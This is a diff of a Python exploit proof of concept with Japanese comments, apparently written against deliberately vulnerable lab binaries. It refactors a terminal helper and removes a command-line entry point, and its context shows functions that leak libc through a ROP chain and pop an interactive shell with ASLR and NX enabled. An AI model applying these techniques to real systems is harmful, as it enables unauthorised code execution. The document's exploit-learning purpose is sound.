@@ -74,29 +74,6 @@ def pop_shell():
     return True
 
 
-# ====================================================================
-# PTY ヘルパ
-# ====================================================================
-def _set_canonical(fd):
-    """特殊文字処理やフロー制御・出力変換を無効化しつつ ICANON は残す
-    (Ctrl-D を EOF として使い、scanf ループを抜けるため)。"""
-    iflag, oflag, cflag, lflag, isp, osp, cc = termios.tcgetattr(fd)
-    iflag &= ~(termios.IXON | termios.IXOFF | termios.ICRNL | termios.INLCR
-               | termios.ISTRIP | termios.IGNCR)
-    oflag &= ~termios.OPOST   # \n→\r\n 変換を無効化。忘れるとリーク値に 0x0d が混入する。
-    lflag &= ~(termios.ECHO | termios.ECHOE | termios.ECHOK | termios.ECHONL
-               | termios.ISIG | termios.IEXTEN)
-    lflag |= termios.ICANON
-    cc = list(cc)
-    for k in (termios.VERASE, termios.VKILL, termios.VWERASE, termios.VREPRINT,
-              termios.VLNEXT, termios.VINTR, termios.VQUIT, termios.VSUSP):
-        cc[k] = b"\x00"
-    cc[termios.VEOF] = b"\x04"   # Ctrl-D = EOF
-    termios.tcsetattr(fd, termios.TCSANOW, [iflag, oflag, cflag, lflag, isp, osp, cc])
-
-
-
-
 def _do_leak(mfd, elf, libc):
     """1 段目チェーンを送って puts をリークし、libc ベースを返す。失敗時 None。"""
     chain = flat(
@@ -125,7 +102,7 @@ def leak_libc():
     elf = ELF(binary("hello_vuln_aslr"), checksec=False)
     libc = elf.libc
     mfd, sfd = pty.openpty()
-    _set_canonical(sfd)
+    set_tty_canonical(sfd)
     p = subprocess.Popen(["./hello_vuln_aslr"], stdin=sfd, stdout=sfd, stderr=sfd,
                          close_fds=True)
     os.close(sfd)
@@ -171,7 +148,7 @@ def pop_shell_nx(retries=12):
 
     for attempt in range(retries):
         mfd, sfd = pty.openpty()
-        _set_canonical(sfd)
+        set_tty_canonical(sfd)
         # バイナリは x64/ にあるので common.binary() で解決する（以前は "./hello_vuln_nx"
         # を直接叩いていて、この経路が一度も走っていなかったため気づかなかった）
         p = subprocess.Popen(argv("hello_vuln_nx"), stdin=sfd, stdout=sfd, stderr=sfd,
@@ -211,21 +188,6 @@ def pop_shell_nx(retries=12):
             return True
     log.failure("%d 回試行しましたが失敗しました", retries)
     return False
-
-
-def main():
-    ap = argparse.ArgumentParser(description="ASLR 有効のままの hello 攻略 PoC")
-    grp = ap.add_mutually_exclusive_group()
-    grp.add_argument("--leak", action="store_true", help="突破口 B: puts による libc リーク")
-    grp.add_argument("--nx", action="store_true",
-                     help="突破口 C: NX+ASLR 両有効のまま対話シェル(hello_vuln_nx)")
-    # CLI から呼ばれるので引数は読まない（旧: 直接実行時に --leak/--nx を取っていた）
-    args = ap.parse_args([])
-    if args.leak:
-        return leak_libc()
-    if args.nx:
-        return pop_shell_nx()
-    return pop_shell()
 
 
 def run() -> bool:
